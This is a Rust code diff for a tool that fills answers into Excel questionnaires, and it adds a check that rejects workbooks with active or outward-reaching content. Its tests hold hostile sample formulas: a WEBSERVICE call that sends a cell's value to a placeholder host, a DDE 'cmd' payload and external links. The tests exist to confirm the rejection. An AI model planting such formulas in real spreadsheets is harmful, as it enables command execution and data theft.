@@ -17,6 +17,7 @@ use quick_xml::events::{BytesStart, Event};
 use serde::{Deserialize, Serialize};
 use utoipa::ToSchema;
 
+use super::active::is_inert;
 use super::parse::{ParsedQuestion, Spot};
 use crate::framework_packs::publisher::xlsx::{Cells, ROWS_MAX, Workbook, cell_position};
 use crate::framework_packs::publisher::xml::{attribute, reference};
@@ -81,9 +82,24 @@ pub struct Filling {
 }
 
 /// Whether the file is an Excel workbook that may be kept and given back: no macros, no active
-/// content and no links to other files.
-pub fn returnable(bytes: &[u8]) -> bool {
-    content_matches(XLSX, bytes)
+/// content and nothing that reaches out of the file.
+pub fn returnable(bytes: &[u8], visitor: bool) -> bool {
+    content_matches(XLSX, bytes) && is_inert(bytes, visitor)
+}
+
+/// Whether an answer in every place found leaves a file that reads back as it should.
+pub fn can_fill(bytes: Vec<u8>, asked: &[Asked]) -> bool {
+    let answers = asked
+        .iter()
+        .filter_map(|asked| {
+            Some(Filling {
+                place: asked.place.clone()?,
+                choice: asked.choices.first().cloned(),
+                answer: "0".to_owned(),
+            })
+        })
+        .collect();
+    fill(bytes, answers).is_some()
 }
 
 /// Whether the file is an archive, as a workbook is, rather than text.
@@ -120,6 +136,9 @@ struct Validation {
     kind: String,
     areas: Vec<Area>,
     formula: String,
+    /// The choices as newer versions of Excel store them when one has a comma: quoted as in CSV,
+    /// where the formula splits it.
+    listed: Option<String>,
 }
 
 /// What a sheet says about its cells besides their values.
@@ -138,7 +157,7 @@ impl Rules {
         let mut cell = None;
         let mut validation: Option<Validation> = None;
         let mut areas = String::new();
-        let (mut in_formula, mut in_areas) = (false, false);
+        let (mut in_formula, mut in_list, mut in_areas) = (false, false, false);
         let mut ranges = 0usize;
         loop {
             let event = reader.read_event().ok()?;
@@ -169,11 +188,18 @@ impl Rules {
                                 kind: attribute(&element, "type").unwrap_or_default(),
                                 areas: Vec::new(),
                                 formula: String::new(),
+                                listed: None,
                             };
                             // An empty element has a type but no formula: it allows anything.
                             validation = (!is_empty).then_some(found);
                         }
                         "formula1" => in_formula = !is_empty,
+                        "list" => {
+                            in_list = !is_empty;
+                            if let Some(validation) = &mut validation {
+                                validation.listed = Some(String::new());
+                            }
+                        }
                         // Validations with a list on another sheet name their cells in an element.
                         "sqref" => in_areas = !is_empty && validation.is_some(),
                         _ => {}
@@ -182,6 +208,7 @@ impl Rules {
                 Event::End(element) => match element.local_name().as_ref() {
                     "c" => cell = None,
                     "formula1" => in_formula = false,
+                    "list" => in_list = false,
                     "sqref" => in_areas = false,
                     "dataValidation" => {
                         if let Some(mut found) = validation.take() {
@@ -201,13 +228,21 @@ impl Rules {
                 Event::Text(text) => {
                     if in_areas {
                         areas.push_str(&text.xml10_content());
-                    } else if in_formula && let Some(validation) = &mut validation {
-                        validation.formula.push_str(&text.xml10_content());
+                    } else if let Some(validation) = &mut validation {
+                        if in_list && let Some(listed) = &mut validation.listed {
+                            listed.push_str(&text.xml10_content());
+                        } else if in_formula {
+                            validation.formula.push_str(&text.xml10_content());
+                        }
                     }
                 }
-                Event::GeneralRef(entity) if in_formula => {
+                Event::GeneralRef(entity) => {
                     if let Some(validation) = &mut validation {
-                        validation.formula.push(reference(&entity)?);
+                        if in_list && let Some(listed) = &mut validation.listed {
+                            listed.push(reference(&entity)?);
+                        } else if in_formula {
+                            validation.formula.push(reference(&entity)?);
+                        }
                     }
                 }
                 Event::Eof => return Some(rules),
@@ -406,6 +441,18 @@ impl Lists<'_> {
     }
 }
 
+/// The choices of a list whose items may be quoted: `Yes,"Yes, partially",No`.
+fn listed_choices(listed: &str) -> Option<Vec<String>> {
+    if listed.len() > LIST_LENGTH_MAX {
+        return None;
+    }
+    let mut reader = csv::ReaderBuilder::new()
+        .has_headers(false)
+        .from_reader(listed.as_bytes());
+    let record = reader.records().next()?.ok()?;
+    usable(record.iter())
+}
+
 /// The choices without blanks and repeats, or `None` when there are none or too many.
 fn usable<'a>(choices: impl Iterator<Item = &'a str>) -> Option<Vec<String>> {
     let mut found: Vec<String> = Vec::new();
@@ -494,7 +541,7 @@ pub fn locate(bytes: Vec<u8>, visitor: bool, questions: &[ParsedQuestion]) -> Ve
         }
         // A sheet that cannot be written, however its rows are laid out, is found out now and not
         // when the answers are ready.
-        if can_fill(
+        if can_fill_sheet(
             &xml,
             found.iter().filter_map(|(_, asks)| asks.place.as_ref()),
         ) {
@@ -507,7 +554,7 @@ pub fn locate(bytes: Vec<u8>, visitor: bool, questions: &[ParsedQuestion]) -> Ve
 }
 
 /// Whether every one of `places`, all in the sheet `xml`, can be written.
-fn can_fill<'a>(xml: &str, places: impl Iterator<Item = &'a AnswerPlace>) -> bool {
+fn can_fill_sheet<'a>(xml: &str, places: impl Iterator<Item = &'a AnswerPlace>) -> bool {
     let mut changes = Changes::new();
     for place in places {
         let AnswerPlace::Cell {
@@ -552,7 +599,10 @@ fn ask(
                     row.checked_sub(first.rows.0)?,
                     column.checked_sub(first.columns.0)?,
                 );
-                choices = lists.choices(sheet, &validation.formula, moved)?;
+                choices = match &validation.listed {
+                    Some(listed) => listed_choices(listed)?,
+                    None => lists.choices(sheet, &validation.formula, moved)?,
+                };
             }
             // A number or a date, which an answer in words is not.
             "whole" | "decimal" | "date" | "time" => return None,
@@ -587,11 +637,16 @@ fn ask(
 enum Content {
     Text(String),
     Number(String),
+    Boolean(bool),
 }
 
 impl Content {
-    /// A choice from a list of numbers is a number, as Excel stores it when it is picked.
+    /// A choice from a list of numbers is a number, and TRUE or FALSE a truth value, as Excel
+    /// stores them when they are picked.
     fn choice(choice: &str) -> Self {
+        if matches!(choice, "TRUE" | "FALSE") {
+            return Self::Boolean(choice == "TRUE");
+        }
         let digits = choice.strip_prefix('-').unwrap_or(choice);
         let (whole, fraction) = digits.split_once('.').unwrap_or((digits, "0"));
         let is_number = [whole, fraction]
@@ -636,6 +691,8 @@ impl Content {
     fn stored(&self) -> &str {
         match self {
             Self::Text(text) | Self::Number(text) => text,
+            Self::Boolean(true) => "TRUE",
+            Self::Boolean(false) => "FALSE",
         }
     }
 }
@@ -646,7 +703,7 @@ type Changes = BTreeMap<u32, BTreeMap<u32, Content>>;
 /// The workbook with the answers in their cells, or `None` when it cannot be filled in without
 /// changing anything else.
 pub fn fill(bytes: Vec<u8>, answers: Vec<Filling>) -> Option<Vec<u8>> {
-    if !returnable(&bytes) {
+    if !returnable(&bytes, false) {
         return None;
     }
     let mut sheets: BTreeMap<String, Changes> = BTreeMap::new();
@@ -699,7 +756,7 @@ pub fn fill(bytes: Vec<u8>, answers: Vec<Filling>) -> Option<Vec<u8>> {
         parts.insert("xl/workbook.xml".to_owned(), recalculated(&workbook)?);
     }
     let filled = repack(&bytes, &parts)?;
-    if !returnable(&filled) {
+    if !returnable(&filled, false) {
         return None;
     }
 
@@ -868,6 +925,10 @@ fn write_cell(
         Content::Number(number) => out.push_str(&format!(
             "<{prefix}c r=\"{name}\"{style}><{prefix}v>{number}</{prefix}v></{prefix}c>"
         )),
+        Content::Boolean(value) => out.push_str(&format!(
+            "<{prefix}c r=\"{name}\"{style} t=\"b\"><{prefix}v>{}</{prefix}v></{prefix}c>",
+            u8::from(*value)
+        )),
         Content::Text(text) => {
             let text = quick_xml::escape::escape(text.as_str());
             out.push_str(&format!(
@@ -892,11 +953,12 @@ fn fill_sheet(xml: &str, changes: &Changes) -> Option<String> {
     // Everything before `copied` is in `out`.
     let mut copied = 0;
     let mut column_styles: Vec<(u32, u32, String)> = Vec::new();
-    let mut row_number = 0;
+    let mut row_number = 0u32;
     let mut row_style = None;
     let mut row_prefix = String::new();
     let mut left: BTreeMap<u32, Content> = BTreeMap::new();
     // The last cell read in an answered row: cells out of order could hide one that is there.
+    let mut in_answered = false;
     let mut last_column = None;
     // The answered cell being read: where its content goes and its style.
     let mut replacing: Option<(u32, String, Option<String>)> = None;
@@ -925,10 +987,16 @@ fn fill_sheet(xml: &str, changes: &Changes) -> Option<String> {
                     }
                 }
                 "row" => {
+                    let earlier = row_number;
                     row_number = match attribute(&element, "r") {
                         Some(number) => number.parse().ok()?,
-                        None => row_number + 1,
+                        None => earlier.checked_add(1)?,
                     };
+                    // Two rows with one number would show the answer in one and not the other.
+                    if row_number <= earlier {
+                        return None;
+                    }
+                    in_answered = false;
                     let is_set = |name: &str| {
                         attribute(&element, name)
                             .is_some_and(|value| matches!(value.as_str(), "1" | "true"))
@@ -940,6 +1008,7 @@ fn fill_sheet(xml: &str, changes: &Changes) -> Option<String> {
                     // A row with a question is never empty.
                     if !is_empty && let Some(answers) = changes.remove(&row_number) {
                         left = answers;
+                        in_answered = true;
                         last_column = None;
                         out.push_str(&xml[copied..start]);
                         // A height nobody set by hand is measured again, so a long answer shows.
@@ -952,12 +1021,15 @@ fn fill_sheet(xml: &str, changes: &Changes) -> Option<String> {
                         copied = end;
                     }
                 }
-                "c" if !left.is_empty() => {
+                "c" if in_answered => {
                     let (column, row) = cell_position(&attribute(&element, "r")?)?;
                     if row != row_number || last_column.is_some_and(|last| column <= last) {
                         return None;
                     }
                     last_column = Some(column);
+                    if left.is_empty() {
+                        continue;
+                    }
                     out.push_str(&xml[copied..start]);
                     copied = start;
                     write_before(
@@ -1047,7 +1119,7 @@ pub(super) mod tests {
             ),
             (
                 "xl/_rels/workbook.xml.rels",
-                r#"<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="a" Type="sheet" Target="worksheets/sheet1.xml"/><Relationship Id="b" Type="sheet" Target="worksheets/sheet2.xml"/></Relationships>"#,
+                r#"<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="a" Type="worksheet" Target="worksheets/sheet1.xml"/><Relationship Id="b" Type="worksheet" Target="worksheets/sheet2.xml"/></Relationships>"#,
             ),
             ("xl/worksheets/sheet1.xml", SHEET),
             (
@@ -1128,6 +1200,30 @@ pub(super) mod tests {
                 .unwrap()
                 .contains(r#"</sheets><calcPr fullCalcOnLoad="1"/>"#)
         );
+        // TRUE and a choice with a comma go in as the dropdown offers them.
+        let listed = "<x12ac:list>TRUE,\"Yes, partly\"</x12ac:list>";
+        assert_eq!(
+            Rules::read(&format!(
+                "<dataValidation type=\"list\" sqref=\"A1\">{listed}</dataValidation>"
+            ))
+            .and_then(|rules| listed_choices(rules.validations[0].listed.as_ref()?)),
+            Some(vec!["TRUE".to_owned(), "Yes, partly".to_owned()])
+        );
+        assert_eq!(Content::choice("TRUE"), Content::Boolean(true));
+        // A file that would fetch, run or send something is not given back.
+        for formula in [
+            "1+_xlfn.WEBSERVICE(\"https://example.com/\"&amp;B4)",
+            "cmd|'/c calc'!A0",
+            "'C:\\[Book.xlsx]Sheet'!A1",
+        ] {
+            let sheet = SHEET.replace("B4<", &format!("{formula}<"));
+            assert!(!is_inert(&zip(&[("xl/worksheets/a.dat", &sheet)]), true));
+        }
+        for kind in ["externalLink", "oleObject", "connections"] {
+            let relations =
+                format!("<Relationships><Relationship Type=\"x/{kind}\"/></Relationships>");
+            assert!(!is_inert(&zip(&[("xl/_rels/a.rels", &relations)]), true));
+        }
         // A place that turns out to hold a formula is refused.
         assert!(fill(book(), vec![filling(place("C4", None), None, "x")]).is_none());
     }
